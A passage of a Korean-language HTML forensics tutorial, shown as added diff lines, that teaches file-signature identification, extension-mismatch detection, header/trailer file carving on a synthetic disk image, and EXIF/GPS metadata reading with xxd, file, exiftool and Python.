+00000000: 25 50 44 46 2d 31 2e 37 0a 25 e2 e3 cf d3 0a 31  %PDF-1.7.%.....1
+504b0304
+00000000: 5351 4c69 7465 2066 6f72 6d61 7420 3300  SQLite format 3.
+00000012: 0000 ffe1 0136 4578 6966 0000 4d4d 002a  .....6Exif..MM.*</pre>
+    <p>이 출력에서 읽을 것들입니다.</p>
+    <ul>
+      <li><code>xxd</code>의 기본은 <b>2바이트(4자) 단위 묶음</b>이라 <code>8950 4e47</code>처럼 보이고, <code>-g 1</code>을 주면 1바이트씩 <code>25 50 44 46</code>으로 나옵니다. <code>hexdump -C</code>는 1바이트 단위에 오른쪽 ASCII를 <code>|…|</code>로 감쌉니다.</li>
+      <li>한 줄은 16바이트입니다. 다음 줄의 주소가 <code>00000010</code>(16진수, 10진수로 16)입니다. 주소는 항상 16진수입니다.</li>
+      <li><code>-l 길이</code>는 읽을 바이트 수, <code>-s 오프셋</code>은 시작 위치입니다. 마지막 줄 <code>xxd -s 0x12 …photo.jpg</code>는 JPEG 안쪽의 <code>FF E1</code>(APP1) → 길이 <code>01 36</code>(310바이트) → <code>Exif\0\0</code> → <code>4D 4D 00 2A</code>(TIFF 헤더, <code>MM</code>은 빅 엔디언)까지 보여 줍니다. 3장에서 이 구조를 해석합니다.</li>
+      <li><code>-p</code>는 주소와 ASCII 없이 이어진 16진수만 출력합니다(<code>504b0304</code>). 스크립트에 넘기기 좋습니다. 반대로 <code>xxd -r</code>은 16진수 텍스트를 바이너리로 되돌립니다.</li>
+    </ul>
+    <div class="warn"><b>엔디언(byte order)에 주의</b>여러 바이트짜리 숫자는 저장 순서가 형식마다 다릅니다. PNG 청크 길이 <code>00 00 00 0D</code>는 빅 엔디언(앞쪽이 큰 자리)으로 13입니다. pcap의 <code>D4 C3 B2 A1</code>은 같은 값을 리틀 엔디언으로 쓴 것이라 <code>A1B2C3D4</code>의 뒤집힌 모양입니다. 값이 이상하게 크게 읽히면 엔디언부터 의심합니다.</div>
+
+    <h3 id="signatures-disguise"><span class="num">2-3</span>확장자 위장 찾기</h3>
+    <p><code>file</code> 명령은 시그니처(매직 데이터베이스)로 형식을 판별합니다. 확장자를 바꿔도 결과가 같습니다.</p>
+<pre class="code" data-run="false">$ file evidence_note.txt notes.txt budget.pdf minutes.docx photo.jpg History
+$ mv evidence_note.txt evidence_note.png
+$ file evidence_note.png
+$ mv evidence_note.png evidence_note.txt</pre>
+<pre class="output" data-run="false">evidence_note.txt: PNG image data, 48 x 32, 8-bit/color RGB, non-interlaced
+notes.txt:         ASCII text
+budget.pdf:        PDF document, version 1.7, 1 pages
+minutes.docx:      Microsoft Word 2007+
+photo.jpg:         JPEG image data, JFIF standard 1.01, aspect ratio, density 1x1, segment length 16, Exif Standard: [TIFF image data, big-endian, direntries=5, manufacturer=ExampleCam, model=EC-100, software=ExampleEdit 1.0, GPS-Data], baseline, precision 8, 64x48, components 3
+History:           SQLite 3.x database, last written using SQLite version 3050004, file counter 2, database pages 2, cookie 0x1, schema 4, UTF-8, version-valid-for 2
+evidence_note.png: PNG image data, 48 x 32, 8-bit/color RGB, non-interlaced</pre>
+    <p>이름이 <code>.txt</code>이든 <code>.png</code>이든 결과는 PNG입니다. 같은 일을 파이썬으로 해 보면 시그니처 표를 직접 만들 수 있고, <b>이름과 내용의 불일치</b>만 골라낼 수 있습니다. 아래는 <code>photo.png</code>인데 JPEG, <code>update.pdf</code>인데 윈도 실행 파일(<code>MZ</code>)인 파일이 섞인 합성 목록입니다.</p>
+<pre class="code"><span class="k">import</span> struct
+<span class="k">import</span> zlib
+
+<span class="c"># (오프셋, 시그니처, 형식 이름, 흔한 확장자)</span>
+SIGS = [
+    (<span class="num">0</span>, <span class="s">b"\x89PNG\r\n\x1a\n"</span>, <span class="s">"PNG"</span>, {<span class="s">"png"</span>}),
+    (<span class="num">0</span>, <span class="s">b"\xff\xd8\xff"</span>, <span class="s">"JPEG"</span>, {<span class="s">"jpg"</span>, <span class="s">"jpeg"</span>}),
+    (<span class="num">0</span>, <span class="s">b"GIF87a"</span>, <span class="s">"GIF"</span>, {<span class="s">"gif"</span>}),
+    (<span class="num">0</span>, <span class="s">b"GIF89a"</span>, <span class="s">"GIF"</span>, {<span class="s">"gif"</span>}),
+    (<span class="num">0</span>, <span class="s">b"%PDF-"</span>, <span class="s">"PDF"</span>, {<span class="s">"pdf"</span>}),
+    (<span class="num">0</span>, <span class="s">b"PK\x03\x04"</span>, <span class="s">"ZIP 계열"</span>, {<span class="s">"zip"</span>, <span class="s">"docx"</span>, <span class="s">"xlsx"</span>, <span class="s">"pptx"</span>, <span class="s">"jar"</span>, <span class="s">"apk"</span>, <span class="s">"odt"</span>}),
+    (<span class="num">0</span>, <span class="s">b"\x1f\x8b\x08"</span>, <span class="s">"GZIP"</span>, {<span class="s">"gz"</span>, <span class="s">"tgz"</span>}),
+    (<span class="num">0</span>, <span class="s">b"7z\xbc\xaf\x27\x1c"</span>, <span class="s">"7-Zip"</span>, {<span class="s">"7z"</span>}),
+    (<span class="num">0</span>, <span class="s">b"Rar!\x1a\x07"</span>, <span class="s">"RAR"</span>, {<span class="s">"rar"</span>}),
+    (<span class="num">0</span>, <span class="s">b"\x7fELF"</span>, <span class="s">"ELF 실행 파일"</span>, {<span class="s">""</span>, <span class="s">"so"</span>, <span class="s">"elf"</span>}),
+    (<span class="num">0</span>, <span class="s">b"MZ"</span>, <span class="s">"Windows PE"</span>, {<span class="s">"exe"</span>, <span class="s">"dll"</span>, <span class="s">"sys"</span>}),
+    (<span class="num">0</span>, <span class="s">b"SQLite format 3\x00"</span>, <span class="s">"SQLite"</span>, {<span class="s">"db"</span>, <span class="s">"sqlite"</span>, <span class="s">"history"</span>}),
+    (<span class="num">0</span>, <span class="s">b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1"</span>, <span class="s">"OLE2(구형 Office)"</span>, {<span class="s">"doc"</span>, <span class="s">"xls"</span>, <span class="s">"ppt"</span>}),
+    (<span class="num">0</span>, <span class="s">b"\xd4\xc3\xb2\xa1"</span>, <span class="s">"pcap(리틀 엔디언)"</span>, {<span class="s">"pcap"</span>}),
+    (<span class="num">4</span>, <span class="s">b"ftyp"</span>, <span class="s">"MP4/MOV 계열"</span>, {<span class="s">"mp4"</span>, <span class="s">"mov"</span>, <span class="s">"m4a"</span>}),
+    (<span class="num">257</span>, <span class="s">b"ustar"</span>, <span class="s">"TAR"</span>, {<span class="s">"tar"</span>}),
+]
+
+
+<span class="k">def</span> identify(data):
+    <span class="k">for</span> off, sig, name, exts <span class="k">in</span> SIGS:
+        <span class="k">if</span> data[off:off + <span class="p">len</span>(sig)] == sig:
+            <span class="k">return</span> name, exts
+    <span class="k">return</span> <span class="s">"알 수 없음(텍스트 또는 시그니처 없음)"</span>, <span class="k">None</span>
+
+
+<span class="k">def</span> png():
+    <span class="k">def</span> ch(k, b):
+        <span class="k">return</span> struct.pack(<span class="s">"&gt;I"</span>, <span class="p">len</span>(b)) + k + b + struct.pack(<span class="s">"&gt;I"</span>, zlib.crc32(k + b))
+    <span class="k">return</span> (<span class="s">b"\x89PNG\r\n\x1a\n"</span> + ch(<span class="s">b"IHDR"</span>, struct.pack(<span class="s">"&gt;IIBBBBB"</span>, <span class="num">1</span>, <span class="num">1</span>, <span class="num">8</span>, <span class="num">2</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">0</span>))
+            + ch(<span class="s">b"IDAT"</span>, zlib.compress(<span class="s">b"\x00\xff\x00\x00"</span>)) + ch(<span class="s">b"IEND"</span>, <span class="s">b""</span>))
+
+
+files = {
+    <span class="s">"readme.txt"</span>: <span class="s">b"hello, coms\n"</span>,
+    <span class="s">"notice.txt"</span>: png(),                                   <span class="c"># 이름은 txt, 내용은 PNG</span>
+    <span class="s">"invoice.pdf"</span>: <span class="s">b"%PDF-1.7\n%\xe2\xe3\xcf\xd3\n"</span>,
+    <span class="s">"report.docx"</span>: <span class="s">b"PK\x03\x04\x14\x00\x06\x00"</span>,
+    <span class="s">"photo.png"</span>: <span class="s">b"\xff\xd8\xff\xe0\x00\x10JFIF\x00"</span>,      <span class="c"># 이름은 png, 내용은 JPEG</span>
+    <span class="s">"video.mp4"</span>: <span class="s">b"\x00\x00\x00\x18ftypmp42\x00\x00\x00\x00"</span>,
+    <span class="s">"update.pdf"</span>: <span class="s">b"MZ\x90\x00\x03\x00\x00\x00"</span>,           <span class="c"># PDF처럼 보이는 윈도 실행 파일</span>
+}
+<span class="k">for</span> name, data <span class="k">in</span> files.items():
+    kind, exts = identify(data)
+    ext = name.rsplit(<span class="s">"."</span>, <span class="num">1</span>)[-<span class="num">1</span>]
+    flag = <span class="s">"-"</span> <span class="k">if</span> exts <span class="k">is</span> <span class="k">None</span> <span class="k">else</span> (<span class="s">"OK"</span> <span class="k">if</span> ext <span class="k">in</span> exts <span class="k">else</span> <span class="s">"불일치!"</span>)
+    <span class="p">print</span>(<span class="s">f"{name:12s} 첫 4바이트 {data[:4].hex():8s} -&gt; {kind:22s} [{flag}]"</span>)</pre>
+<pre class="output" data-run="false">readme.txt   첫 4바이트 68656c6c -&gt; 알 수 없음(텍스트 또는 시그니처 없음) [-]
+notice.txt   첫 4바이트 89504e47 -&gt; PNG                    [불일치!]
+invoice.pdf  첫 4바이트 25504446 -&gt; PDF                    [OK]
+report.docx  첫 4바이트 504b0304 -&gt; ZIP 계열                 [OK]
+photo.png    첫 4바이트 ffd8ffe0 -&gt; JPEG                   [불일치!]
+video.mp4    첫 4바이트 00000018 -&gt; MP4/MOV 계열             [OK]
+update.pdf   첫 4바이트 4d5a9000 -&gt; Windows PE             [불일치!]</pre>
+    <p>실제 도구는 시그니처 수천 개를 갖고 있지만 원리는 위와 같습니다. 이 방법이 놓치는 것도 있습니다.</p>
+    <ul>
+      <li><b>폴리글롯(polyglot)</b>: 두 형식으로 동시에 해석되는 파일입니다. 예를 들어 JPEG 뒤에 ZIP을 이어 붙이면(<code>cat a.jpg b.zip &gt; c.jpg</code>) 이미지 뷰어는 JPEG로 열고, <code>unzip</code>은 끝의 중앙 디렉터리를 찾아 ZIP으로 엽니다. 시그니처 한 곳만 보면 하나만 잡힙니다(8장).</li>
+      <li><b>앞부분만 맞춘 가짜</b>: 맨 앞 4바이트만 PNG로 쓰고 나머지는 다른 내용이면 <code>file</code>이 속을 수 있습니다. 구조(청크 길이·CRC)가 맞는지까지 확인합니다.</li>
+      <li><b>시그니처가 없는 형식</b>: 텍스트, CSV, 스크립트, 일부 원시 데이터는 매직 바이트가 없어 <code>data</code> 또는 <code>ASCII text</code>로만 나옵니다. 내용을 읽어서 판단합니다.</li>
+    </ul>
+    <div class="tip"><b>CTF 요령: 열리지 않는 파일의 4단계</b>① <code>file</code> ② <code>xxd | head</code>로 시그니처 확인 ③ 틀렸으면 <b>헤더만 의심</b>(예: PNG 시그니처 바이트 하나가 바뀌어 있음)해서 표와 비교해 고치기 ④ <code>strings</code>로 읽을 수 있는 글자 찾기. 입문 문제의 상당수가 여기서 끝납니다.</div>
+
+    <h3 id="signatures-carving"><span class="num">2-4</span>헤더·트레일러로 파일 카빙하기</h3>
+    <p>파일을 지우면 대부분의 파일 시스템은 <b>목록(메타데이터)만 지우고 내용은 그대로 둡니다</b>(4장). 파티션이 망가져 목록이 아예 없을 수도 있습니다. 이럴 때는 디스크 이미지를 통째로 훑어 <b>헤더 시그니처를 찾고, 트레일러(또는 길이 정보)까지 잘라 내는</b> 카빙을 씁니다. 대표 도구는 <code>foremost</code>, <code>scalpel</code>, <code>photorec</code>이고, <code>binwalk</code>는 한 파일 안에 묻힌 다른 파일을 찾는 데도 씁니다.</p>
+    <p>아래는 무작위 바이트 사이에 PNG, JPEG, ZIP, PDF를 묻은 5천여 바이트의 가상 디스크 이미지를 만들고 직접 카빙하는 코드입니다. 이미지 안에는 <b>파일 시스템이 없으므로</b> 오로지 시그니처만 단서입니다.</p>
+<pre class="code"><span class="k">import</span> hashlib
+<span class="k">import</span> io
+<span class="k">import</span> random
+<span class="k">import</span> struct
+<span class="k">import</span> zipfile
+<span class="k">import</span> zlib
+
+
+<span class="k">def</span> chunk(kind, body):
+    <span class="k">return</span> struct.pack(<span class="s">"&gt;I"</span>, <span class="p">len</span>(body)) + kind + body + struct.pack(<span class="s">"&gt;I"</span>, zlib.crc32(kind + body))
+
+
+<span class="k">def</span> make_png():
+    rows = <span class="s">b""</span>.join(<span class="s">b"\x00"</span> + <span class="p">bytes</span>((x * <span class="num">8</span> + y) % <span class="num">256</span> <span class="k">for</span> x <span class="k">in</span> <span class="p">range</span>(<span class="num">40</span>) <span class="k">for</span> _ <span class="k">in</span> <span class="p">range</span>(<span class="num">3</span>)) <span class="k">for</span> y <span class="k">in</span> <span class="p">range</span>(<span class="num">24</span>))
+    <span class="k">return</span> (<span class="s">b"\x89PNG\r\n\x1a\n"</span> + chunk(<span class="s">b"IHDR"</span>, struct.pack(<span class="s">"&gt;IIBBBBB"</span>, <span class="num">40</span>, <span class="num">24</span>, <span class="num">8</span>, <span class="num">2</span>, <span class="num">0</span>, <span class="num">0</span>, <span class="num">0</span>))
+            + chunk(<span class="s">b"IDAT"</span>, zlib.compress(rows)) + chunk(<span class="s">b"IEND"</span>, <span class="s">b""</span>))
+
+
+<span class="k">def</span> make_jpeg_like():
+    <span class="c"># 구조만 흉내 낸 합성 JPEG: EXIF 안에 "썸네일 JPEG"가 또 들어 있다</span>
+    thumb = <span class="s">b"\xff\xd8\xff\xdb"</span> + <span class="s">b"T"</span> * <span class="num">20</span> + <span class="s">b"\xff\xd9"</span>
+    app1 = <span class="s">b"Exif\x00\x00"</span> + thumb
+    <span class="k">return</span> <span class="s">b"\xff\xd8\xff\xe1"</span> + struct.pack(<span class="s">"&gt;H"</span>, <span class="p">len</span>(app1) + <span class="num">2</span>) + app1 + <span class="s">b"\xff\xdb"</span> + <span class="s">b"S"</span> * <span class="num">60</span> + <span class="s">b"\xff\xd9"</span>
+
+
+<span class="k">def</span> make_zip():
+    buf = io.BytesIO()
+    <span class="k">with</span> zipfile.ZipFile(buf, <span class="s">"w"</span>, zipfile.ZIP_STORED) <span class="k">as</span> z:
+        z.writestr(zipfile.ZipInfo(<span class="s">"memo.txt"</span>, (<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">10</span>, <span class="num">20</span>, <span class="num">0</span>)), <span class="s">"carving demo\n"</span>)
+    <span class="k">return</span> buf.getvalue()
+
+
+rnd = random.Random(<span class="num">7</span>)
+filler = <span class="k">lambda</span> n: rnd.randbytes(n)
+parts = [(<span class="s">"png"</span>, make_png()), (<span class="s">"jpg"</span>, make_jpeg_like()), (<span class="s">"zip"</span>, make_zip()), (<span class="s">"pdf"</span>, <span class="s">b"%PDF-1.4\n1 0 obj&lt;&lt;&gt;&gt;endobj\n%%EOF\n"</span>)]
+disk, truth = filler(<span class="num">1000</span>), {}
+<span class="k">for</span> kind, data <span class="k">in</span> parts:
+    truth[kind] = (<span class="p">len</span>(disk), data)
+    disk += data + filler(<span class="num">700</span> + <span class="num">37</span> * <span class="p">len</span>(kind))
+<span class="p">print</span>(<span class="s">"가상 디스크 크기:"</span>, <span class="p">len</span>(disk), <span class="s">"바이트"</span>)
+
+<span class="c"># --- 카빙: 헤더 위치를 찾고, 트레일러까지 잘라 낸다 ---</span>
+HEAD = {<span class="s">"png"</span>: <span class="s">b"\x89PNG\r\n\x1a\n"</span>, <span class="s">"jpg"</span>: <span class="s">b"\xff\xd8\xff"</span>, <span class="s">"zip"</span>: <span class="s">b"PK\x03\x04"</span>, <span class="s">"pdf"</span>: <span class="s">b"%PDF-"</span>}
+TAIL = {<span class="s">"png"</span>: (<span class="s">b"IEND\xaeB`\x82"</span>, <span class="num">0</span>), <span class="s">"jpg"</span>: (<span class="s">b"\xff\xd9"</span>, <span class="num">0</span>), <span class="s">"zip"</span>: (<span class="s">b"PK\x05\x06"</span>, <span class="num">18</span>), <span class="s">"pdf"</span>: (<span class="s">b"%%EOF"</span>, <span class="num">1</span>)}
+
+
+<span class="k">def</span> find_all(data, sig):
+    pos, hits = data.find(sig), []
+    <span class="k">while</span> pos != -<span class="num">1</span>:
+        hits.append(pos)
+        pos = data.find(sig, pos + <span class="num">1</span>)
+    <span class="k">return</span> hits
+
+
+starts = <span class="p">sorted</span>((p, k) <span class="k">for</span> k, sig <span class="k">in</span> HEAD.items() <span class="k">for</span> p <span class="k">in</span> find_all(disk, sig))
+covered = <span class="num">0</span>
+<span class="k">for</span> i, (start, kind) <span class="k">in</span> <span class="p">enumerate</span>(starts):
+    <span class="k">if</span> start &lt; covered:
+        <span class="p">print</span>(<span class="s">f"{kind} 헤더 {start:#07x}: 앞 파일 안쪽의 중첩 헤더라 건너뜀"</span>)
+        <span class="k">continue</span>
+    <span class="c"># 다른 종류 파일의 헤더가 나오기 전까지가 탐색 범위</span>
+    limit = next((p <span class="k">for</span> p, k <span class="k">in</span> starts[i + <span class="num">1</span>:] <span class="k">if</span> k != kind), <span class="p">len</span>(disk))
+    tail, extra = TAIL[kind]
+    <span class="c"># JPEG는 안쪽 썸네일 때문에 FFD9가 여러 번 나온다 -&gt; 범위 안의 "마지막" FFD9를 쓴다</span>
+    first = disk.find(tail, start) + <span class="p">len</span>(tail) + extra
+    end = disk.rfind(tail, start, limit) + <span class="p">len</span>(tail) + extra <span class="k">if</span> kind == <span class="s">"jpg"</span> <span class="k">else</span> first
+    carved, covered = disk[start:end], end
+    ok = carved == truth[kind][<span class="num">1</span>]
+    <span class="p">print</span>(<span class="s">f"{kind} 시작 {start:#07x} 길이 {len(carved):5d} sha256 {hashlib.sha256(carved).hexdigest()[:12]} 원본과 일치: {ok}"</span>)
+    <span class="k">if</span> kind == <span class="s">"jpg"</span>:
+        <span class="p">print</span>(<span class="s">f"  (첫 FFD9에서 멈추면 길이 {first - start}바이트로 잘림)"</span>)</pre>
+<pre class="output" data-run="false">가상 디스크 크기: 5495 바이트
+png 시작 0x003e8 길이   989 sha256 cbb760320e29 원본과 일치: True
+jpg 시작 0x00af0 길이   102 sha256 3e83c3200133 원본과 일치: True
+  (첫 FFD9에서 멈추면 길이 38바이트로 잘림)
+jpg 헤더 0x00afc: 앞 파일 안쪽의 중첩 헤더라 건너뜀
+zip 시작 0x00e81 길이   127 sha256 a612f576a42f 원본과 일치: True
+pdf 시작 0x0122b 길이    33 sha256 df2fc30cd274 원본과 일치: True</pre>
+    <p>JPEG에서 눈여겨볼 점이 있습니다. JPEG 안의 EXIF에는 <b>썸네일 JPEG가 또 들어 있어서</b> <code>FF D8 FF</code> 헤더와 <code>FF D9</code> 트레일러가 파일 하나 안에 두 번 나옵니다. 첫 <code>FF D9</code>에서 멈추면 파일이 잘리고, 안쪽 헤더를 새 파일의 시작으로 오인하면 쪼가리가 늘어납니다. 위 코드는 안쪽 헤더를 건너뛰고, 다음 파일의 헤더 전까지의 마지막 트레일러를 썼습니다. 실제 카빙 도구는 JPEG 세그먼트 길이를 따라가는 식으로 구조를 검증합니다.</p>
+    <p>디스크 이미지에 <code>file</code>을 쓰면 형식 판별이 안 되고, <code>xxd -s</code>로 알려진 위치를 직접 볼 수 있습니다.</p>
+<pre class="code" data-run="false">$ file disk.img
+$ xxd -s 1000 -l 16 disk.img
+$ xxd -s 3713 -l 8 disk.img
+$ strings -n 8 disk.img | tail -3</pre>
+<pre class="output" data-run="false">disk.img: data
+000003e8: 8950 4e47 0d0a 1a0a 0000 000d 4948 4452  .PNG........IHDR
+00000e81: 504b 0304 1400 0000                      PK......
+memo.txtPK
+C%PDF-1.4
+1 0 obj&lt;&lt;&gt;&gt;endobj</pre>
+    <p>첫 두 줄은 위 파이썬이 알려 준 PNG의 시작 위치(<code>0x3e8</code> = 10진수 1000)를, 세 번째는 ZIP 시작(<code>0xe81</code> = 3713)을 가리킵니다. <code>strings</code>가 찾은 <code>memo.txt</code>는 ZIP 안 파일 이름이고, ZIP 헤더가 파일 이름을 평문으로 담기 때문에 압축된 내용보다 먼저 눈에 띕니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>카빙의 한계</th><th>이유</th><th>대응</th></tr>
+      <tr><td>조각난 파일(fragmentation)</td><td>큰 파일은 디스크에 여러 덩어리로 흩어져 저장되는데, 연속된 바이트를 가정하면 중간에 다른 파일이 섞임</td><td>PhotoRec처럼 구조를 검증하는 도구, 파일 시스템 메타데이터 복구를 우선</td></tr>
+      <tr><td>트레일러 없는 형식</td><td>GZIP, 많은 영상 형식은 끝 표식이 없음</td><td>헤더의 길이 필드나 형식 규칙으로 끝 계산</td></tr>
+      <tr><td>덮어쓴 영역</td><td>새 파일이 같은 자리를 쓴 경우 복구 불가</td><td>가능한 한 빨리 이미징</td></tr>
+      <tr><td>거짓 양성</td><td>우연히 시그니처와 같은 바이트가 나타남(2~3바이트 시그니처는 특히 흔함)</td><td>구조 검증(CRC, 길이)과 해시 확인</td></tr>
+    </table></div>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>확장자만 보고 열거나 실행한다 → 모르는 실행 파일은 격리된 가상 환경에서만 다룹니다(<code>MZ</code>, <code>7F ELF</code>로 시작하면 실행 파일).</li>
+      <li><code>file</code>이 <code>data</code>라고 하면 "깨진 파일"이라고 포기한다 → 앞부분 몇 바이트가 바뀌었을 수 있으니 형식별 시그니처와 비교해 고쳐 봅니다.</li>
+      <li>카빙 결과를 원본 이미지와 같은 폴더에 쏟아 낸다 → 산출물은 별도 폴더에 두고 각 파일의 해시를 기록합니다(1장).</li>
+      <li>트레일러를 처음 만난 곳에서 자른다 → 썸네일처럼 파일 안에 파일이 들어 있는 경우를 확인합니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. 첫 바이트가 <code>89 50 4E 47 0D 0A 1A 0A</code>인 파일의 이름이 <code>memo.txt</code>입니다. 어떤 파일인가요?</summary><span class="ans">PNG 이미지</span> — 확장자는 바꿀 수 있지만 시그니처는 내용에 속합니다. 이미지 뷰어로 열거나 확장자를 <code>.png</code>로 바꿔 확인합니다.</details>
+      <details><summary>Q2. <code>.docx</code> 파일을 <code>xxd</code>로 열었더니 <code>50 4B 03 04</code>로 시작합니다. 손상된 파일일까요?</summary><span class="ans">아니오, 정상입니다</span> — docx는 ZIP 컨테이너입니다. 내부에 <code>word/document.xml</code>이 있는지로 Word 문서임을 확인합니다.</details>
+      <details><summary>Q3. 카빙할 때 JPEG에서 처음 만난 <code>FF D9</code>까지만 자르면 어떤 문제가 생길 수 있나요?</summary><span class="ans">EXIF 썸네일이 가진 <code>FF D9</code>에서 멈춰 파일이 잘린다</span> — JPEG 안에 썸네일 JPEG가 있으면 시작·끝 마커가 두 번 나옵니다. 안쪽 헤더를 건너뛰고 마지막 트레일러(또는 세그먼트 구조)를 따라가야 합니다.</details>
+      <details><summary>Q4. 파일 시스템이 지워진 디스크 이미지에서 파일을 찾는 도구들의 공통 원리는?</summary><span class="ans">헤더 시그니처를 찾고 트레일러·길이까지 잘라 내는 카빙</span> — 파일 이름과 시각 같은 메타데이터는 복구되지 않는다는 한계도 알아 둡니다.</details>
+    </div>
+    <div class="tip"><b>🧩 2장 미니 과제</b>① 직접 만든 텍스트·PDF·ZIP 파일의 확장자를 서로 바꿔 놓고 <code>file</code>과 <code>xxd -l 16</code>으로 진짜 형식을 맞혀 보세요. ② 위 카빙 코드의 <code>TAIL</code> 표에 GIF(<code>GIF89a</code> 헤더, 트레일러 <code>3B</code>)를 추가해 가짜 GIF를 디스크에 넣고 찾아 보세요. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 중 "열리지 않는 파일" 유형을 하나 골라 4단계 순서로 풀고, 어떤 시그니처로 판단했는지 한 줄 적습니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="signatures"> 2장 완료</label>
+  </section>
+  <section class="part" id="metadata" data-part="metadata">
+    <h2>3. 메타데이터: EXIF, 문서 속성, 압축 파일</h2>
+    <p class="lead">파일은 본문 말고도 <b>"파일에 대한 정보"</b>를 같이 들고 다닙니다. 카메라 모델, 촬영 좌표, 작성자, 저장 시각이 그 예입니다. 본인도 모르게 남은 정보라서 단서가 되고, 같은 이유로 유출 경로가 됩니다.</p>
+    <p>메타데이터(metadata)는 "데이터에 대한 데이터"입니다. 사진 속 장면은 본문이고, 그 사진이 어떤 기기로 언제 어디서 찍혔는지는 메타데이터입니다. 이 장은 가장 자주 나오는 세 곳, <b>이미지(EXIF)</b>, <b>문서(Office·PDF)</b>, <b>압축 파일(ZIP)</b>의 구조를 직접 읽습니다. 모든 파일은 합성 자료이고, 좌표도 공개된 시내 한복판의 값을 임의로 넣은 예입니다.</p>
+    <div class="warn"><b>도구로 증거 파일을 직접 열지 않습니다</b>워드나 이미지 편집기로 증거 파일을 열고 저장하면 수정자와 저장 시각이 바뀝니다. 읽기 전용 도구(<code>exiftool</code>, <code>unzip -l</code>)로 <b>사본</b>을 읽고, 쓰기 옵션(<code>-all=</code> 등)은 결과를 새 파일로 내보내는 <code>-o</code>와 함께 씁니다. <code>exiftool</code>은 같은 이름에 덮어쓰면 <code>_original</code> 백업을 만들지만 증거 폴더에서는 아예 쓰지 않는 게 원칙입니다.</div>
+
+    <h3 id="metadata-exif"><span class="num">3-1</span>EXIF와 GPS 좌표</h3>
+    <p><b>EXIF(Exchangeable image file format)</b>는 JPEG(그리고 TIFF, 일부 PNG·HEIC)에 들어가는 촬영 정보 묶음입니다. JPEG 안에서는 <code>FF E1</code> 마커의 APP1 세그먼트에 <code>Exif\0\0</code>라는 이름표 다음 <b>TIFF 구조</b>가 통째로 들어 있습니다. 2장에서 본 <code>xxd -s 0x12 photo.jpg</code>의 마지막 부분이 바로 이 입구입니다. 실제 도구는 이 구조를 풀어 사람이 읽는 형태로 보여 줍니다.</p>
+<pre class="code" data-run="false">$ exiftool -s -Make -Model -Software -DateTimeOriginal -OffsetTimeOriginal -GPSLatitude -GPSLongitude -GPSAltitude photo.jpg
+$ exiftool -n -s -GPSLatitude -GPSLongitude photo.jpg
+$ exiftool -all= -o clean.jpg photo.jpg
+$ exiftool -s -Make -GPSLatitude clean.jpg
+$ ls -l clean.jpg photo.jpg | awk '{print $5, $9}'</pre>
+<pre class="output" data-run="false">Make                            : ExampleCam
+Model                           : EC-100
+Software                        : ExampleEdit 1.0
+DateTimeOriginal                : 2026:03:14 10:20:31
+OffsetTimeOriginal              : +09:00
+GPSLatitude                     : 37 deg 33' 59.40" N
+GPSLongitude                    : 126 deg 58' 40.80" E
+GPSAltitude                     : 38 m Above Sea Level
+GPSLatitude                     : 37.5665
+GPSLongitude                    : 126.978
+    1 image files created
+931 clean.jpg
+1261 photo.jpg</pre>
+    <p>읽을 점은 다음과 같습니다.</p>
+    <ul>
+      <li><code>Make</code>·<code>Model</code>·<code>Software</code>: 촬영 기기와 마지막으로 저장한 프로그램입니다. 카메라가 만든 원본 사진이라면 <code>Software</code>가 제조사 펌웨어 이름이고, 편집 프로그램 이름이면 <b>한 번 이상 저장</b>된 사본이라는 단서가 됩니다.</li>
+      <li><code>DateTimeOriginal</code>: 찍은 시각인데 <b>시간대 정보가 없는 기기의 시계 값</b>입니다. EXIF 2.31(2016)에서 추가된 <code>OffsetTimeOriginal</code>이 있을 때만 UTC와의 차이(<code>+09:00</code>)를 알 수 있습니다. 반면 GPS 시각(<code>GPSTimeStamp</code>)은 항상 UTC입니다. 두 값이 같이 있으면 기기 시계가 맞았는지 비교할 수 있습니다.</li>
+      <li><code>GPSLatitude/Longitude</code>: <b>도·분·초 세 개의 분수</b>로 저장되고 <code>N/S</code>, <code>E/W</code> 참조 값이 방향을 정합니다. 서쪽 경도와 남쪽 위도는 음수로 바꿔 지도 도구에 넣습니다. <code>-n</code>은 도구가 계산한 십진수(37.5665, 126.978)를 보여 줍니다.</li>
+      <li><code>-all= -o clean.jpg</code>로 메타데이터를 모두 없앤 사본을 만들었더니 크기가 1261바이트에서 931바이트로 줄었고 <code>Make</code>와 GPS도 비었습니다. 올릴 사진에서 위치를 지우는 방어 쪽 사용법입니다.</li>
+    </ul>
+    <p>도구가 없을 때도 읽을 수 있도록, 바이트에서 직접 풀어 보는 코드도 해 봅니다. 합성 EXIF가 든 184바이트짜리 JPEG 조각을 16진수로 실어 두었으니 TIFF 머리글의 <b>엔디언</b>을 읽고, IFD(항목 표)를 따라 가서 GPS 분수를 십진수로 바꿉니다.</p>
+<pre class="code"><span class="k">import</span> struct
+
+SIZE = {<span class="num">1</span>: <span class="num">1</span>, <span class="num">2</span>: <span class="num">1</span>, <span class="num">3</span>: <span class="num">2</span>, <span class="num">4</span>: <span class="num">4</span>, <span class="num">5</span>: <span class="num">8</span>}      <span class="c"># BYTE, ASCII, SHORT, LONG, RATIONAL(분자/분모 2개)</span>
+
+<span class="c"># 합성 JPEG의 앞부분: SOI(FFD8) + APP1(FFE1, 길이 00B2) + "Exif\0\0" + TIFF(MM\0*...) + EOI(FFD9)</span>
+JPEG_HEX = <span class="s">"""
+ffd8ffe100b24578696600004d4d002a000000080003010f00020000000b000000320110
+0002000000070000003d882500040000000100000044000000004578616d706c6543616d
+0045432d31303000000400010002000000024e00000000020005000000030000007a0003
+000200000002450000000004000500000003000000920000000000000025000000010000
+002100000001000002520000000a0000007e000000010000003a00000001000001980000
+000affd9
+"""</span>
+jpeg = <span class="p">bytes</span>.fromhex(JPEG_HEX.replace(<span class="s">"\n"</span>, <span class="s">""</span>))
